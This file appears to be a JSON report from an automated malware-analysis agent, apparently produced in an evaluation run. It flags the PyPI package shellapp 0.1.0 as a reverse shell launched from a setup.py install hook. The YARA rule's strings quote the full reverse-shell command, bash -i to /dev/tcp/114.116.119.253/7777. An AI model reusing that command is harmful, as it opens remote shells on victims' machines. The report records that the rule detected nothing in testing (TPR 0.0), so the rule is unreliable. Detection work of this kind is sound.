@@ -1,0 +1,120 @@
+{
+  "package": {
+    "name": "shellapp",
+    "version": "0.1.0",
+    "sha256": "ffbfe5c3abcc27b3d417380e17962c1d28765c69a59718790bf39c74a983d0a1",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "reverse_shell",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Lời gọi os.system thực thi bash để mở shell tới địa chỉ IP cố định.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 0,
+        "snippet": ""
+      },
+      "evidence_ids": [
+        "E1",
+        "E2",
+        "E4"
+      ]
+    }
+  ],
+  "iocs": [],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 5) chạy mã khi cài gói PyPI shellapp==0.1.0",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:11",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_reverse_shell\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"ffbfe5c3abcc27b3d417380e17962c1d28765c69a59718790bf39c74a983d0a1\"\n        package = \"shellapp==0.1.0\"\n        behavior = \"reverse_shell\"\n    strings:\n        $code0 = \"os.system(\\\"bash -c 'bash -i >& /dev/tcp/114.116.119.253/7777 <&1\" ascii\n        $api0 = \"os.system(\" ascii\n        $api1 = \"cmdclass\" ascii\n    condition:\n        filesize < 2MB and ((any of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 6528,
+    "seconds": 65.02,
+    "ram_peak_mb": 407.2,
+    "ram_agent_peak_mb": 86.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 2,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 6,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 1,
+      "family_filter": "reverse_shell",
+      "meets_target": false,
+      "ms": 109
+    },
+    "package_subdir": "2023-05-15-shellapp-v0.1.0/shellapp-0.1.0"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_030506_904940_2023-05-15-shellapp-v0.1.0.jsonl"
+}
